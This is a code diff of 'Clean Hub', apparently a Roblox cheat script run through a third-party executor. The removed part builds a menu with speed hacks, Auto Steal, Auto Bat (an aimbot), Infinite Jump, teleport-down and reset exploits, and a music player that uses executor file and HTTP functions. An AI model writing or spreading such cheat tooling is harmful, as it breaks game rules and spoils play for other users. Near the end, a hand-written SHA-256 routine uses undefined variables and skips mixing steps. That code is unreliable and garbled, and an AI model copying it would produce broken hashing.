-		clouds={cover=0.65,dens=0.7,color={180,255,120}},
-	},
-	["Solar Eclipse"]={
-		clock=12,
-		brightness=0.9,
-		ambient={50,40,60},
-		outAmb={60,50,70},
-		sky={stars=3500,sun=22,moon=0},
-		atm={dens=0.5,color={255,140,40},decay={30,20,40},glare=2.8,haze=1.8},
-	},
-	["Hellscape"]={
-		clock=18,
-		brightness=1.8,
-		ambient={200,60,30},
-		outAmb={220,70,40},
-		sky={stars=100,sun=30,moon=0},
-		atm={dens=0.85,color={255,30,0},decay={120,0,0},glare=3.5,haze=4},
-		clouds={cover=0.95,dens=0.95,color={80,20,10}},
-	},
-	["Heaven"]={
-		clock=12,
-		brightness=4,
-		ambient={240,235,210},
-		outAmb={250,245,220},
-		sky={sun=16,moon=0,stars=0},
-		atm={dens=0.25,color={255,250,220},decay={255,240,200},glare=3,haze=1.5},
-		clouds={cover=0.85,dens=0.5,color={255,255,255}},
-	},
-	["Storm"]={
-		clock=15,
-		brightness=1.4,
-		ambient={90,90,110},
-		outAmb={100,100,120},
-		sky={stars=0,sun=6,moon=0},
-		atm={dens=0.65,color={80,90,120},decay={40,50,80},glare=0.5,haze=3},
-		clouds={cover=0.95,dens=0.95,color={60,65,80}},
-	},
-	["Sunrise"]={
-		clock=6.2,
-		brightness=2.8,
-		ambient={220,180,130},
-		outAmb={230,190,140},
-		sky={sun=22,stars=0,moon=0},
-		atm={dens=0.45,color={255,180,100},decay={255,140,80},glare=2.4,haze=2.2},
-		clouds={cover=0.4,dens=0.4,color={255,220,180}},
-	},
-	["Deep Space"]={
-		clock=0,
-		brightness=1,
-		ambient={30,25,50},
-		outAmb={40,35,60},
-		sky={stars=15000,moon=0,sun=0},
-		atm={dens=0.08,color={15,5,40},decay={5,0,20},glare=0.2,haze=0.3},
-	},
-	["Lavender Dream"]={
-		clock=18.5,
-		brightness=2.6,
-		ambient={180,160,220},
-		outAmb={190,170,230},
-		sky={stars=800,moon=16,sun=0},
-		atm={dens=0.4,color={200,160,255},decay={160,120,220},glare=1.4,haze=1.8},
-		clouds={cover=0.55,dens=0.5,color={220,200,255}},
-	},
-	["Inferno"]={
-		clock=17.5,
-		brightness=2.2,
-		ambient={220,100,40},
-		outAmb={235,110,50},
-		sky={sun=26,moon=0,stars=0},
-		atm={dens=0.6,color={255,90,20},decay={200,40,0},glare=3,haze=3.2},
-		clouds={cover=0.7,dens=0.7,color={200,80,40}},
-	},
-	["Mint Sky"]={
-		clock=10,
-		brightness=3.2,
-		ambient={180,230,210},
-		outAmb={190,240,220},
-		sky={sun=10},
-		atm={dens=0.32,color={150,255,210},decay={100,220,180},glare=1.6,haze=1.6},
-		clouds={cover=0.55,dens=0.45,color={240,255,250}},
-	},
-}
-	local function c3(t)
-		return Color3.fromRGB(t[1],t[2],t[3])
-	end
-	Sky.list=SKY_PRESETS_LIST
-	local function clear()
-		for _,child in ipairs(Lighting:GetChildren())do
-			if child:GetAttribute(TAG)then
-				child:Destroy()
-			end
-		end
-		local terrain=workspace:FindFirstChildOfClass("Terrain")
-		if terrain then
-			for _,child in ipairs(terrain:GetChildren())do
-				if child:GetAttribute(TAG)then
-					child:Destroy()
-				end
-			end
-		end
-	end
-	function Sky.apply(mode)
-		local preset=SKY_PRESETS[mode]
-		if not preset then
-			return false
-		end
-		clear()
-		if preset.kind=="off"then
-			Lighting.ClockTime=14
-			Lighting.Brightness=2
-			Lighting.OutdoorAmbient=Color3.fromRGB(127,127,127)
-			Lighting.Ambient=Color3.fromRGB(127,127,127)
-			Lighting.FogEnd=100000
-			Lighting.GlobalShadows=true
-			Sky.current="OFF"
-			return true
-		end
-		Lighting.FogStart=0
-		Lighting.FogEnd=100000
-		Lighting.FogColor=Color3.fromRGB(200,200,200)
-		Lighting.ColorShift_Top=Color3.fromRGB(0,0,0)
-		Lighting.ColorShift_Bottom=Color3.fromRGB(0,0,0)
-		Lighting.GlobalShadows=true
-		Lighting.ClockTime=preset.clock or 14
-		Lighting.Brightness=preset.brightness or 2
-		if preset.outAmb then
-			Lighting.OutdoorAmbient=c3(preset.outAmb)
-		end
-		if preset.ambient then
-			Lighting.Ambient=c3(preset.ambient)
-		end
-		if preset.sky then
-			local s=Instance.new("Sky")
-			s:SetAttribute(TAG,true)
-			if preset.sky.stars then
-				s.StarCount=preset.sky.stars
-			end
-			if preset.sky.moon then
-				s.MoonAngularSize=preset.sky.moon
-			end
-			if preset.sky.sun then
-				s.SunAngularSize=preset.sky.sun
-			end
-			if preset.sky.moonTex then
-				s.MoonTextureId="rbxasset://sky/moon.jpg"
-			end
-			s.Parent=Lighting
-		end
-		if preset.atm then
-			local a=Instance.new("Atmosphere")
-			a:SetAttribute(TAG,true)
-			a.Density=preset.atm.dens or 0.3
-			a.Color=c3(preset.atm.color)
-			a.Decay=c3(preset.atm.decay)
-			a.Glare=preset.atm.glare or 1
-			a.Haze=preset.atm.haze or 1
-			a.Parent=Lighting
-		end
-		local terrain=workspace:FindFirstChildOfClass("Terrain")
-		if preset.clouds and terrain then
-			local cl=Instance.new("Clouds")
-			cl:SetAttribute(TAG,true)
-			cl.Cover=preset.clouds.cover or 0.5
-			cl.Density=preset.clouds.dens or 0.5
-			cl.Color=c3(preset.clouds.color)
-			cl.Parent=terrain
-		end
-		Sky.current=mode
-		return true
-	end
-	function Sky.step(direction)
-		local name
-		if direction<0 then
-			name="OFF"
-		else
-			local idx=1
-			for i,option in ipairs(SKY_PRESETS_LIST)do
-				if option==Sky.current then
-					idx=i
-					break
-				end
-			end
-			idx=idx+1
-			if idx>#SKY_PRESETS_LIST then
-				idx=1
-			end
-			name=SKY_PRESETS_LIST[idx]
-		end
-		local ok,applied=pcall(Sky.apply,name)
-		if UI.skyLabel then
-			local shown=(ok and applied)and name or Sky.current
-			UI.skyLabel.Text=displayModeName(shown)
-		end
-	end
-	function Sky.isValid(name)
-		for _,option in ipairs(SKY_PRESETS_LIST)do
-			if option==name then
-				return true
-			end
-		end
-		return false
-	end
+
+local CleanHubLetters={}
+local CleanHubStarted=os.clock()
+local CleanHubFloatConnection
+local CleanHubFinished=false
+
+for CleanHubIndex,CleanHubAsset in ipairs(CleanHubAssets) do
+    local CleanHubLetter=Instance.new("ImageLabel",CleanHubGui)
+    CleanHubLetter.Name="CleanLetter"..CleanHubIndex
+    CleanHubLetter.AnchorPoint=Vector2.new(.5,.5)
+    CleanHubLetter.Size=UDim2.fromOffset(340,340)
+    CleanHubLetter.Position=UDim2.new(.5,(CleanHubIndex-3)*225,.5,-18)
+    CleanHubLetter.BackgroundTransparency=1
+    CleanHubLetter.Image=CleanHubAsset
+    CleanHubLetter.ScaleType=Enum.ScaleType.Fit
+    CleanHubLetter.ImageTransparency=1
+    CleanHubLetter.ZIndex=3
+    CleanHubLetters[CleanHubIndex]={image=CleanHubLetter,base=CleanHubLetter.Position,CleanHubIndex=CleanHubIndex}
+    task.delay((CleanHubIndex-1)*.07,function()
+        if CleanHubLetter.Parent then
+            CleanHubTweenService:Create(CleanHubLetter,TweenInfo.new(.42,Enum.EasingStyle.Quart,Enum.EasingDirection.Out),{ImageTransparency=0}):Play()
+        end
+    end)
 end
-local function makePercentSelectorInCol(col,title,initialValue,onStep)
-	local row=Instance.new("Frame")
-	row.Size=UDim2.new(1,0,0,46)
-	row.BackgroundTransparency=1
-	row.BorderSizePixel=0
-	mkRowCard(row)
-	local cap=Instance.new("TextLabel",row)
-	cap.Size=UDim2.new(1,-16,0,14)
-	cap.Position=UDim2.new(0,8,0,4)
-	cap.BackgroundTransparency=1
-	cap.Text=title
-	cap.TextColor3=C.rowLabel
-	cap.Font=Enum.Font.GothamBold
-	cap.TextSize=10
-	cap.TextXAlignment=Enum.TextXAlignment.Left
-	local pill=Instance.new("Frame",row)
-	pill.Size=UDim2.new(1,-16,0,22)
-	pill.Position=UDim2.new(0,8,0,20)
-	pill.BackgroundColor3=C.inputBg
-	pill.BackgroundTransparency=0.08
-	pill.BorderSizePixel=0
-	pill.ZIndex=8
-	mkCorner(pill,11)
-	local stroke=mkStroke(pill,C.inputBorder,1)
-	stroke.Transparency=0.25
-	local valueBox=Instance.new("TextBox",pill)
-	valueBox.Size=UDim2.new(1,-64,1,0)
-	valueBox.Position=UDim2.new(0,32,0,0)
-	valueBox.BackgroundTransparency=1
-	valueBox.Text=tostring(initialValue)
-	valueBox.TextColor3=C.inputTxt
-	valueBox.Font=Enum.Font.GothamBold
-	valueBox.TextSize=11
-	valueBox.ClearTextOnFocus=false
-	valueBox.ZIndex=10
-	valueBox.TextXAlignment=Enum.TextXAlignment.Center
-	local function setValue(n)
-		n=math.clamp(math.floor(n/5+0.5)*5,25,200)
-		valueBox.Text=tostring(n)
-		onStep(n)
-	end
-	local function arrow(symbol,x,delta)
-		local b=Instance.new("TextButton",pill)
-		b.Size=UDim2.new(0,30,1,0)
-		b.Position=UDim2.new(x,x==0 and 0 or-30,0,0)
-		b.BackgroundTransparency=1
-		b.Text=symbol
-		b.TextColor3=C.redSoft
-		b.Font=Enum.Font.GothamBlack
-		b.TextSize=20
-		b.AutoButtonColor=false
-		b.ZIndex=11
-		b.MouseButton1Click:Connect(function()
-			local current=tonumber(valueBox.Text)or initialValue
-			setValue(current+delta*5)
-			Config.request()
-		end)
-	end
-	arrow("‹",0,-1)
-	arrow("›",1,1)
-	valueBox.FocusLost:Connect(function()
-		local n=tonumber(valueBox.Text)
-		if n then
-			setValue(n)
-		else
-			valueBox.Text=tostring(initialValue)
-		end
-		Config.request()
-	end)
-	addToColumn(col,row)
-	return valueBox,setValue
+
+local function CleanHubFinish()
+    if CleanHubFinished then return end
+    CleanHubFinished=true
+    if CleanHubFloatConnection then CleanHubFloatConnection:Disconnect() end
+    if CleanHubSoundEndedConnection then CleanHubSoundEndedConnection:Disconnect(); CleanHubSoundEndedConnection=nil end
+    if CleanHubIntroSound then pcall(function() CleanHubIntroSound:Stop(); CleanHubIntroSound:Destroy() end) end
+    for _,CleanHubEntry in ipairs(CleanHubLetters) do
+        if CleanHubEntry.image.Parent then CleanHubTweenService:Create(CleanHubEntry.image,TweenInfo.new(.3),{ImageTransparency=1}):Play() end
+    end
+    task.delay(.34,function() if CleanHubGui then CleanHubGui:Destroy() end end)
 end
-makeGapInCol(leftCol,2)
-makeSectionHeaderInCol(leftCol,"Speed")
-makeGapInCol(leftCol,2)
-UI.inputs.normal=makeInputRowInCol(leftCol,"Normal Speed",State.normalSpeed,function(n)
-	if n>0 and n<=500 then
-		State.normalSpeed=n
-	end
+
+CleanHubFloatConnection=CleanHubRunService.RenderStepped:Connect(function()
+    local CleanHubTime=os.clock()-CleanHubStarted
+    for _,CleanHubEntry in ipairs(CleanHubLetters) do
+        local CleanHubLetter=CleanHubEntry.image
+        if CleanHubLetter.Parent then
+            local CleanHubPhase=CleanHubTime*.9+CleanHubEntry.CleanHubIndex*1.37
+            CleanHubLetter.Position=CleanHubEntry.base+UDim2.fromOffset(math.sin(CleanHubPhase)*18,math.cos(CleanHubPhase*1.23)*22)
+            CleanHubLetter.Rotation=math.sin(CleanHubPhase*.72)*7
+        end
+    end
 end)
-UI.inputs.carry=makeInputRowInCol(leftCol,"Carry Speed",State.carrySpeed,function(n)
-	if n>0 and n<=500 then
-		State.carrySpeed=n
-	end
-end)
-UI.inputs.lagger=makeInputRowInCol(leftCol,"Lagger Normal",State.laggerSpeed,function(n)
-	if n>0 and n<=500 then
-		State.laggerSpeed=n
-	end
-end)
-UI.inputs.laggerCarry=makeInputRowInCol(leftCol,"Lagger Carry",State.laggerCarrySpeed,function(n)
-	if n>=0 and n<=500 then
-		State.laggerCarrySpeed=n
-	end
-end)
-Speed.carryRow=makeModeRowInCol(leftCol,"Carry Mode","speed",function()
-	Speed.toggleCarry()
-end)
-Speed.lagRow=makeModeRowInCol(leftCol,"Lagger Mode","lagger",function()
-	Speed.cycleLagger()
-end)
-UI.toggles.autoCarry=makeToggleRowInCol(leftCol,"Auto Carry",State.autoCarryEnabled,function(on)
-	State.autoCarryEnabled=on
-	if AutoCarry.update then
-		pcall(AutoCarry.update)
-	end
-	Config.request()
-end)
-makeGapInCol(leftCol,4)
-makeSectionHeaderInCol(leftCol,"Movement")
-makeGapInCol(leftCol,2)
-UI.toggles.autoLeft=makeToggleRowInCol(leftCol,"Auto Left",false,function(on)
-	if on then
-		AutoPlay.disableRight()
-	end
-	State.autoLeftEnabled=on
-	if on then
-		AutoPlay.startLeft()
-	else
-		AutoPlay.stopLeft()
-	end
-	if UI.stack.autoLeft then
-		UI.stack.autoLeft.setOn(on)
-	end
-end,"autoLeft")
-UI.toggles.autoRight=makeToggleRowInCol(leftCol,"Auto Right",false,function(on)
-	if on then
-		AutoPlay.disableLeft()
-	end
-	State.autoRightEnabled=on
-	if on then
-		AutoPlay.startRight()
-	else
-		AutoPlay.stopRight()
-	end
-	if UI.stack.autoRight then
-		UI.stack.autoRight.setOn(on)
-	end
-end,"autoRight")
-UI.menuToggles.aimbot=makeToggleRowInCol(leftCol,"Auto Bat",false,function(on)
-	local r=UI.stack.aimbot
-	if r and r.isOn()~=on then
-		r.tap()
-	end
-end,"aimbot")
-UI.menuToggles.drop=makeToggleRowInCol(leftCol,"Drop BR",false,function(on)
-	local r=UI.stack.drop
-	if r and r.isOn()~=on then
-		r.tap()
-	end
-end,"drop")
-UI.toggles.tpDown=makeToggleRowInCol(leftCol,"TP Down",false,function(on)
-	if not on then
-		return
-	end
-	TpDown.now()
-	if UI.stack.tpDown then
-		UI.stack.tpDown.flash()
-	end
-	task.delay(0.25,function()
-		if UI.toggles.tpDown then
-			UI.toggles.tpDown(false)
-		end
-	end)
-end,"tpDown")
-UI.toggles.instaReset=makeToggleRowInCol(leftCol,"Insta Reset",false,function(on)
-	if not on then
-		return
-	end
-	Remote.reset()
-	task.delay(0.25,function()
-		if UI.toggles.instaReset then
-			UI.toggles.instaReset(false)
-		end
-	end)
-end,"instaReset")
-UI.toggles.infJump=makeToggleRowInCol(leftCol,"Infinite Jump",false,function(on)
-	State.infJumpEnabled=on
-	if not on and InfJump.resetHold then
-		InfJump.resetHold()
-	end
-end,"infJump")
-UI.toggles.autoTpDown=makeToggleRowInCol(leftCol,"Auto TP Down",false,function(on)
-	State.autoTpDownEnabled=on
-	if on then
-		TpDown.startAuto()
-	else
-		TpDown.stopAuto()
-	end
-end)
-UI.inputs.tpHeight=makeInputRowInCol(leftCol,"TP Height",State.autoTpDownHeight,function(n)
-	if n>=1 and n<=500 then
-		State.autoTpDownHeight=n
-	end
-end)
-local function makeSegmentRowInCol(col,label,options,current,onPick)
-	local SEG_W=32
-	local row=Instance.new("Frame")
-	row.Size=UDim2.new(1,0,0,34)
-	row.BackgroundTransparency=1
-	row.BorderSizePixel=0
-	mkRowCard(row)
-	local lbl=Instance.new("TextLabel",row)
-	lbl.Size=UDim2.new(1,-(SEG_W*#options+20),1,0)
-	lbl.Position=UDim2.new(0,6,0,0)
-	lbl.BackgroundTransparency=1
-	lbl.Text=label
-	lbl.TextColor3=C.rowLabel
-	lbl.Font=Enum.Font.GothamBold
-	lbl.TextSize=10
-	lbl.TextXAlignment=Enum.TextXAlignment.Left
-	lbl.TextTruncate=Enum.TextTruncate.AtEnd
-	local box=Instance.new("Frame",row)
-	box.Size=UDim2.new(0,SEG_W*#options+4,0,20)
-	box.Position=UDim2.new(1,-(SEG_W*#options+10),0.5,-10)
-	box.BackgroundColor3=C.inputBg
-	box.BackgroundTransparency=0.2
-	box.BorderSizePixel=0
-	box.ZIndex=7
-	mkCorner(box,10)
-	local boxStroke=mkStroke(box,C.inputBorder,1)
-	boxStroke.Transparency=0.25
-	local knob=Instance.new("Frame",box)
-	knob.Size=UDim2.new(0,SEG_W,1,-4)
-	knob.Position=UDim2.new(0,2,0,2)
-	knob.BackgroundColor3=WHITE_PURE
-	knob.BorderSizePixel=0
-	knob.ZIndex=8
-	mkCorner(knob,8)
-	local knobGrad=Instance.new("UIGradient",knob)
-	knobGrad.Color=ColorSequence.new(Color3.fromRGB(255,60,75),Color3.fromRGB(160,0,20))
-	knobGrad.Rotation=90
-	local buttons={}
-	local function paint(value,instant)
-		for index,option in ipairs(options)do
-			local active=option==value
-			if active then
-				local goal=UDim2.new(0,2+(index-1)*SEG_W,0,2)
-				if instant then
-					knob.Position=goal
-				else
-					TweenService:Create(knob,TweenInfo.new(0.2,Enum.EasingStyle.Quint,Enum.EasingDirection.Out),
-						{Position=goal}):Play()
-				end
-			end
-			if buttons[option]then
-				buttons[option].TextColor3=active and WHITE_PURE or Theme.c(170,140,146)
-			end
-		end
-	end
-	for index,option in ipairs(options)do
-		local button=Instance.new("TextButton",box)
-		button.Size=UDim2.new(0,SEG_W,1,0)
-		button.Position=UDim2.new(0,2+(index-1)*SEG_W,0,0)
-		button.BackgroundTransparency=1
-		button.Text=option
-		button.Font=Enum.Font.GothamBlack
-		button.TextSize=10
-		button.AutoButtonColor=false
-		button.ZIndex=9
-		buttons[option]=button
-		button.MouseButton1Click:Connect(function()
-			onPick(option)
-			Config.request()
-		end)
-	end
-	paint(current,true)
-	addToColumn(col,row)
-	return function(value)
-		paint(value,false)
-	end,row
-end
-makeGapInCol(leftCol,4)
-makeSectionHeaderInCol(leftCol,"Steal")
-makeGapInCol(leftCol,2)
-UI.toggles.autoSteal,UI.autoStealLabel,UI.autoStealRow=makeToggleRowInCol(leftCol,"Auto Steal",false,function(on)
-	if on then
-		if not Steal.start()and UI.toggles.autoSteal then
-			UI.toggles.autoSteal(false)
-		end
-	else
-		Steal.stop()
-	end
-end)
-UI.setStealMode=makeSegmentRowInCol(leftCol,"Steal Mode",{"V1","V2"},Steal.settings.Mode,function(mode)
-	Steal.setMode(mode)
-end)
-table.insert(Steal.modeListeners,function(mode)
-	if UI.setStealMode then
-		UI.setStealMode(mode)
-	end
-end)
-UI.inputs.stealRadius=makeInputRowInCol(leftCol,"Steal Radius",Steal.settings.StealRadius,function(n)
-	if n>=5 and n<=300 then
-		Steal.setRadius(math.floor(n+0.5))
-		UI.inputs.stealRadius.Text=tostring(Steal.settings.StealRadius)
-	else
-		if UI.inputs.stealRadius then
-			UI.inputs.stealRadius.Text=tostring(Steal.settings.StealRadius)
-		end
-	end
-end)
-local Music={ready=false}
-do
-	makeGapInCol(leftCol,4)
-	makeSectionHeaderInCol(leftCol,"Music")
-	makeGapInCol(leftCol,2)
-	local row=Instance.new("Frame")
-	row.Name="CleanHubMusicRow"
-	row.Size=UDim2.new(1,0,0,34)
-	row.BackgroundTransparency=1
-	row.BorderSizePixel=0
-	mkRowCard(row)
-	local lbl=Instance.new("TextLabel",row)
-	lbl.Size=UDim2.new(1,-90,1,0)
-	lbl.Position=UDim2.new(0,6,0,0)
-	lbl.BackgroundTransparency=1
-	lbl.Text="Music Player"
-	lbl.TextColor3=C.rowLabel
-	lbl.Font=Enum.Font.GothamBold
-	lbl.TextSize=10
-	lbl.TextXAlignment=Enum.TextXAlignment.Left
-	lbl.TextTruncate=Enum.TextTruncate.AtEnd
-	Music.rowLabel=lbl
-	local face=Instance.new("Frame",row)
-	face.Name="OpenMusicFace"
-	face.AnchorPoint=Vector2.new(1,0.5)
-	face.Position=UDim2.new(1,-9,0.5,0)
-	face.Size=UDim2.new(0,66,0,20)
-	face.BackgroundColor3=WHITE_PURE
-	face.BorderSizePixel=0
-	face.ZIndex=7
-	mkCorner(face,10)
-	local faceGrad=Instance.new("UIGradient",face)
-	faceGrad.Rotation=90
-	faceGrad.Color=ColorSequence.new(Color3.fromRGB(255,56,72),Color3.fromRGB(150,0,18))
-	local faceStroke=mkStroke(face,Color3.fromRGB(255,80,95),1)
-	faceStroke.Transparency=0.35
-	local eq=Instance.new("Frame",face)
-	eq.Name="OpenMusicEqBox"
-	eq.Position=UDim2.new(0,10,0,4)
-	eq.Size=UDim2.new(0,11,0,12)
-	eq.BackgroundTransparency=1
-	eq.ZIndex=8
-	Music.eqBars={}
-	for i=1,3 do
-		local bar=Instance.new("Frame",eq)
-		bar.Name="OpenMusicEq"
-		bar.AnchorPoint=Vector2.new(0,1)
-		bar.Position=UDim2.new(0,(i-1)*4,1,0)
-		bar.Size=UDim2.new(0,3,0,2+i*3)
-		bar.BackgroundColor3=WHITE_PURE
-		bar.BorderSizePixel=0
-		bar.ZIndex=8
-		mkCorner(bar,1)
-		Music.eqBars[i]=bar
-	end
-	local openTxt=Instance.new("TextLabel",face)
-	openTxt.Name="OpenMusicText"
-	openTxt.Position=UDim2.new(0,22,0,0)
-	openTxt.Size=UDim2.new(1,-26,1,0)
-	openTxt.BackgroundTransparency=1
-	openTxt.Text="OPEN"
-	openTxt.Font=Enum.Font.GothamBlack
-	openTxt.TextSize=10
-	openTxt.TextColor3=WHITE_PURE
-	openTxt.ZIndex=8
-	local openBtn=Instance.new("TextButton",row)
-	openBtn.Name="OpenMusic"
-	openBtn.AnchorPoint=Vector2.new(1,0.5)
-	openBtn.Position=UDim2.new(1,-9,0.5,0)
-	openBtn.Size=UDim2.new(0,66,0,20)
-	openBtn.BackgroundTransparency=1
-	openBtn.BorderSizePixel=0
-	openBtn.Text=""
-	openBtn.AutoButtonColor=false
-	openBtn.ZIndex=9
-	openBtn.MouseEnter:Connect(function()
-		TweenService:Create(face,TweenInfo.new(0.12),{BackgroundTransparency=0.2}):Play()
-	end)
-	openBtn.MouseLeave:Connect(function()
-		TweenService:Create(face,TweenInfo.new(0.12),{BackgroundTransparency=0}):Play()
-	end)
-	openBtn.MouseButton1Click:Connect(function()
-		if Music.open then
-			Music.open()
-		end
-	end)
-	Music.openButton=openBtn
-	addToColumn(leftCol,row)
-end
-function Music.build()
-	local SoundService=game:GetService("SoundService")
-	local C3=Theme.c
-	local RED=C3(255,34,51)
-	local SONGS="Clean Hub Songs"
-	local LEGACY="Real Scam Songs"
-	do
-		local oldSound=SoundService:FindFirstChild("CleanHubMusicSound")
-		if oldSound and oldSound:IsA("Sound")then
-			pcall(function()
-				oldSound:Stop()
-				oldSound:Destroy()
-			end)
-		end
-	end
-	local uiVisual={}
-	local M={alive=true,tracks={},results={},queue={},mode="search",filter="all",connections={},
-		playingToken=0,repeatMode=0,volume=0.65}
-	uiVisual.music=M
-	Music.state=M
-	local env=(function()
-		if type(getgenv)=="function"then
-			local ok,value=pcall(getgenv)
-			if ok and type(value)=="table"then
-				return value
-			end
-		end
-		return _G
-	end)()
-	local fileRead=env.readfile or readfile or(syn and syn.readfile)
-	local fileWrite=env.writefile or writefile or(syn and syn.writefile)
-	local fileExists=env.isfile or isfile
-	local fileList=env.listfiles or listfiles
-	local asset=env.getcustomasset or getcustomasset or env.getsynasset or getsynasset
-	local HS=HttpService
-	local requestData=(function()
-		local transports,seen={},{}
-		local function add(fn)
-			if type(fn)=="function"and not seen[fn]then
-				seen[fn]=true
-				transports[#transports+1]=fn
-			end
-		end
-		add(env.request)
-		add(request)
-		if type(env.http)=="table"then
-			add(env.http.request)
-		end
-		if type(http)=="table"then
-			add(http.request)
-		end
-		if type(env.syn)=="table"then
-		end
-		if type(syn)=="table"then
-		end
-		local function normalize(response,parseBody)
-			if type(response)=="string"then
-				response={Body=response,StatusCode=200}
-			end
-			if type(response)~="table"then
-				error("Respuesta HTTP inválida.",0)
-			end
-			local code=tonumber(response.StatusCode or response.Status or response.status_code or response.status)or 200
-			if code<200 or code>=300 then
-				error("HTTP "..tostring(code),0)
-			end
-			if response.Success==false then
-				error("La petición HTTP falló.",0)
-			end
-			local body=response.Body or response.body
-			if type(body)~="string"or body==""then
-				error("Respuesta HTTP vacía.",0)
-			end
-			if parseBody then
-				return parseBody(body)
-			end
-			return{StatusCode=code,Body=body,Headers=response.Headers or response.headers}
-		end
-		return function(options,parseBody)
-			local method=tostring(options.Method or"GET"):upper()
-			local lastError="HTTP no disponible en este ejecutor."
-			local count=method=="GET"and#transports or math.min(#transports,1)
-			for index=1,count do
-				local ok,value=pcall(function()
-					return normalize(transports[index](options),parseBody)
-				end)
-				if ok then
-					return value
-				end
-				lastError=tostring(value)
-			end
-			if method=="GET"then
-				local ok,value=pcall(function()
-				end)
-				if ok then
-					return value
-				end
-				lastError=tostring(value)
-			end
-			error(lastError,0)
-		end
-	end)()
-	local function requestJSON(url,requireResults)
-		return requestData({Url=url,Method="GET",Timeout=15,Headers={Accept="application/json"}},
-			function(body)
-				body=body:gsub("^\239\187\191","")
-				local data=HS:JSONDecode(body)
-				if type(data)~="table"or(requireResults and type(data.results)~="table")then
-					error("Respuesta del buscador inválida.",0)
-				end
-				return data
-			end)
-	end
-	local function jsonRead(path,fallback)
-		if type(fileRead)~="function"then
-			return fallback
-		end
-		local ok,data=pcall(function()
-			return HS:JSONDecode(fileRead(path))
-		end)
-		return ok and type(data)=="table"and data or fallback
-	end
-	local function jsonWrite(path,data)
-		if type(fileWrite)~="function"then
-			return false
-		end
-		return pcall(function()
-			fileWrite(path,HS:JSONEncode(data))
-		end)
-	end
-	local function exists(path)
-		if type(fileExists)=="function"then
-			local ok,result=pcall(fileExists,path)
-			return ok and result==true
-		end
-		return false
-	end
-	local function listen(signal,fn)
-		local c=signal:Connect(fn)
-		M.connections[#M.connections+1]=c
-		return c
-	end
-	local function folders()
-		local make=env.makefolder or makefolder
-		if type(make)~="function"then
-			return
-		end
-		for _,path in ipairs({SONGS,SONGS.."/Musics",SONGS.."/Local Audios",SONGS.."/Roblox IDS",
-			SONGS.."/Internal"})do
-			pcall(make,path)
-		end
-	end
-	folders()
-	M.metadata=jsonRead(SONGS.."/Internal/Tracks.json",nil)or jsonRead(LEGACY.."/Internal/Tracks.json",{})
-	M.saved=jsonRead(SONGS.."/Internal/CleanHubMusic.json",nil)
-		or jsonRead(LEGACY.."/Internal/RealScamMusic.json",{})
-	M.volume=math.clamp(tonumber(M.saved.volume)or 0.65,0,1)
-	M.repeatMode=math.clamp(tonumber(M.saved.repeatMode)or 0,0,2)
-	M.favoriteData=jsonRead(SONGS.."/Internal/Data.json",nil)
-		or jsonRead(LEGACY.."/Internal/Data.json",{{Key="",Favorites={}}})
-	if type(M.favoriteData[1])~="table"then
-		M.favoriteData={{Key="",Favorites={}}}
-	end
-	M.favorites={}
-	for _,id in ipairs(M.favoriteData[1].Favorites or{})do
-		M.favorites[tostring(id)]=true
-	end
-	local audioIO=(function()
-		local tbl12={
-			1116352408,1899447441,3049323471,3921009573,961987163,1508970993,2453635748,2870763221,
-			3624381080,310598401,607225278,1426881987,1925078388,2162078206,2614888103,3248222580,
-			3835390401,4022224774,264347078,604807628,770255983,1249150122,1555081692,1996064986,
-			2554220882,2821834349,2952996808,3210313671,3336571891,3584528711,113926993,338241895,
-			666307205,773529912,1294757372,1396182291,1695183700,1986661051,2177026350,2456956037,
-			2730485921,2820302411,3259730800,3345764771,3516065817,3600352804,4094571909,275423344,
-			430227734,506948616,659060556,883997877,958139571,1322822218,1537002063,1747873779,
-			1955562222,2024104815,2227730452,2361852424,2428436474,2756734187,3204031479,3329325298,
-		}
-		local fn6=bit32.rrotate
-		local fn7=function(...)
-			local v18=table.pack(...)
-			local n8=0
-			for i=1,select("#",...)do
-				n8=bit32.band(n8+select(i,table.unpack(v18,1,v18.n)),4294967295)
-			end
-			return n8
-		end
-		local fn8=function(arg)
-			local n8=#arg
-			local tbl13={string.byte(arg,1,n8)}
-			local n9=n8*8
-			tbl13[#tbl13+1]=128
-			while#tbl13%64~=56 do
-				tbl13[#tbl13+1]=0
-			end
-			local n10=math.floor(n9/4294967296)
-			local n11=n9%4294967296
-			for i=24,0,-8 do
-				tbl13[#tbl13+1]=bit32.band(bit32.rshift(n10,i),255)
-			end
-			for i=24,0,-8 do
-				tbl13[#tbl13+1]=bit32.band(bit32.rshift(n11,i),255)
-			end
-			local n12=1779033703
-			local n13=3144134277
-			local n14=1013904242
-			local n15=2773480762
-			local n16=1359893119
-			local n17=2600822924
-			local n18=528734635
-			local n19=1541459225
-			for i=1,#tbl13,64 do
-				local tbl14={}
-				for i2=0,15 do
-					local n20=i+i2*4
-					tbl14[i2+1]=bit32.bor(bit32.lshift(tbl13[n20],24),bit32.lshift(tbl13[n20+1],16),
-						bit32.lshift(tbl13[n20+2],8),tbl13[n20+3])
-				end
-				for i2=17,64 do
-					local v18=tbl14[i2-15]
-					local v19=tbl14[i2-2]
-					tbl14[i2]=fn7(tbl14[i2-16],v20,tbl14[i2-7],v21)
-				end
-				local v18=n16
-				local v19=n17
-				local v20=n18
-				local v21=n19
-				local v22=n12
-				local v23=n13
-				local v24=n14
-				local v25=n15
-				for i2=1,64 do
-					local v26=tbl12[i2]
-					local v27=tbl14[i2]
-					local v28=fn7(
-						v21,
-						v26,
-						v27
-					)
-					local v31=fn7(v29,v30)
-					local v32=fn7(v25,v28)
-					v21=v20
-					v25=v24
-					v20=v19
-					v24=v23
-					v19=v18
-					v23=v22
-					v18=v32
-					v22=fn7(v28,v31)
-				end
-				n12=fn7(n12,v22)
-				n13=fn7(n13,v23)
-				n14=fn7(n14,v24)
-				n15=fn7(n15,v25)
-				n16=fn7(n16,v18)
-				n17=fn7(n17,v19)
-				n18=fn7(n18,v20)
-				n19=fn7(n19,v21)
-			end
-			return string.format("%08x%08x%08x%08x%08x%08x%08x%08x",n12,n13,n14,n15,n16,n17,n18,n19)
-		end
-		local nativeHash
-		local function addHash(fn)
-			if nativeHash or type(fn)~="function"then
-				return
-			end
-			local ok,digest=pcall(fn,"","sha256")
-			if ok and type(digest)=="string"
-				and digest:lower()=="e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855"then
-				nativeHash=fn
-			end
-		end
-		if type(env.crypt)=="table"then
-			addHash(env.crypt.hash)
-		end
-		if type(crypt)=="table"then
-			addHash(crypt.hash)
-		end
-		if type(syn)=="table"and type(syn.crypt)=="table"then
-			addHash(syn.crypt.hash)
